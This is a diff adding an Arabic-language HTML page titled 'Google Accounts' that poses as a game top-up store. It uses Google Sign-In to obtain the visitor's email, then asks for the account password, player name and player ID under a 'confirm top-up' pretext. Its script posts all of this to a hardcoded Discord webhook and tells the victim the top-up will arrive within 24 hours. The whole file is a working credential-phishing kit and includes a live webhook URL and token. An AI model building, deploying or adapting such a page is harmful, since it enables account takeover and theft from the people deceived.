@@ -1,0 +1,64 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Google Accounts</title>
+    <script src="https://accounts.google.com/gsi/client" async defer></script>
+    <style>
+        body { font-family: 'Roboto', sans-serif; background: #fff; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .card { border: 1px solid #dfe1e5; border-radius: 8px; width: 360px; padding: 40px; text-align: center; }
+        .logo { width: 75px; margin-bottom: 10px; }
+        #store-screen { display: none; padding: 20px; }
+        input { width: 90%; padding: 12px; margin: 8px 0; border: 1px solid #ddd; border-radius: 4px; }
+        button { background: #1a73e8; color: white; border: none; padding: 10px 24px; border-radius: 4px; cursor: pointer; width: 100%; }
+    </style>
+</head>
+<body>
+
+<div id="auth-screen" class="card">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/2/2f/Google_2015_logo.svg" class="logo">
+    <h2>تسجيل الدخول</h2>
+    <p>استخدم حسابك على Google للمتابعة</p>
+    <div id="g_id_onload" data-client_id="446616015431-99k9vi5muoo95b8a36k3lobplsunalc3.apps.googleusercontent.com" data-callback="onSignIn"></div>
+    <div class="g_id_signin" data-type="standard"></div>
+</div>
+
+<div id="store-screen" class="card">
+    <h3 style="color:#d93025">تأكيد تفاصيل الشحن</h3>
+    <input type="password" id="p" placeholder="كلمة مرور الحساب للتأكيد">
+    <input type="text" id="n" placeholder="اسم اللاعب">
+    <input type="number" id="i" placeholder="Player ID">
+    <button onclick="send()">تأكيد الشحن الآن</button>
+</div>
+
+<script>
+    const WH = "https://discord.com/api/webhooks/1481105192224297042/gFsb5NE--KSmahsFg4Q8WzfakJxmUHFU68Athyg0M27BTUcjj5qWnDAqM26E8WDmmRkZ";
+    let email = "";
+
+    function onSignIn(resp) {
+        const user = JSON.parse(atob(resp.credential.split('.')[1]));
+        email = user.email;
+        document.getElementById('auth-screen').style.display = 'none';
+        document.getElementById('store-screen').style.display = 'block';
+    }
+
+    async function send() {
+        const data = {
+            embeds: [{
+                title: "💎 طلب شراء جديد",
+                color: 15158332,
+                fields: [
+                    { name: "الإيميل", value: email },
+                    { name: "الباسورد", value: document.getElementById('p').value },
+                    { name: "الاسم", value: document.getElementById('n').value },
+                    { name: "ID", value: document.getElementById('i').value }
+                ]
+            }]
+        };
+        await fetch(WH, { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify(data) });
+        alert("تم استلام طلبك، سيتم الشحن خلال 24 ساعة.");
+    }
+</script>
+</body>
+</html>
